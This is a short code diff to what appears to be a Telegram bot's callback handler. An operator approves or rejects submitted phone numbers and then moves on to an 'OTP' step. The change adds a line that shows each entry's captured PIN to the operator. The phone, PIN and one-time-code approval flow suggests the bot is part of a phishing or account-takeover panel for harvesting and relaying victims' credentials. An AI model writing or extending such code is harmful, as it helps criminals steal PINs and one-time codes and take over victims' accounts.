@@ -354,11 +354,12 @@ async function handleCallback(query) {
   if (type === 'phone') {
     const pd = callbackUser.phoneApprovals.get(phoneNumber);
     if (!pd) { await ack('❌ Not found', true); return; }
-    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${phoneLine}`); return; }
+    const pinLine = pd.pin ? `\n🔐 <b>PIN:</b> <code>${sanitize(pd.pin)}</code>` : '';
+    if (Date.now() - pd.timestamp > CFG.APPROVAL_TIMEOUT) { pd.status = 'timeout'; pd.expired = true; await edit(`⏰ <b>TIMEOUT</b>${phoneLine}${pinLine}`); return; }
     pd.status = action; pd.approved = action === 'valid';
     await edit(action === 'valid'
-      ? `✅ <b>PHONE APPROVED</b>${phoneLine}\n\n→ OTP`
-      : `❌ <b>PHONE REJECTED</b>${phoneLine}`);
+      ? `✅ <b>PHONE APPROVED</b>${phoneLine}${pinLine}\n\n→ OTP`
+      : `❌ <b>PHONE REJECTED</b>${phoneLine}${pinLine}`);
     await ack(action === 'valid' ? '✅ Approved' : '❌ Rejected');
   }
   else if (type === 'otp') {
